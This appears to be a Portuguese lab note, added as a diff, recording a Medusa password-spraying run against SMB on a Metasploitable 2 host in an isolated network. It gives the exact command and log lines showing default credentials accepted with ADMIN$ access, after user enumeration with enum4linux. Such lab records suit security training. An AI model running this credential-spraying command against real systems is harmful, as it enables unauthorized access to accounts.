@@ -1,0 +1,12 @@
+Medusa 2.3 — password spraying SMB
+Alvo: 192.168.56.102 (Metasploitable 2 em rede host-only)
+
+Comando executado no Kali:
+medusa -h 192.168.56.102 -U usuarios-lab.txt -p msfadmin -M smbnt -t 1 2>&1 | tee medusa-smb-msfadmin.txt
+
+Resultado observado:
+2026-12-04 14:52:53 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: msfadmin (1 of 2, 0 complete) Password: msfadmin (1 of 1 complete)
+2026-12-04 14:52:53 ACCOUNT FOUND: [smbnt] Host: 192.168.56.102 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]
+2026-12-04 14:52:53 ACCOUNT CHECK: [smbnt] Host: 192.168.56.102 (1 of 1, 0 complete) User: admin (2 of 2, 1 complete) Password: msfadmin (1 of 1 complete)
+
+Enumeração de usuários foi feita antes com enum4linux; o usuário msfadmin também apareceu nessa enumeração. A senha única foi aplicada aos dois usuários da lista usada no comando.
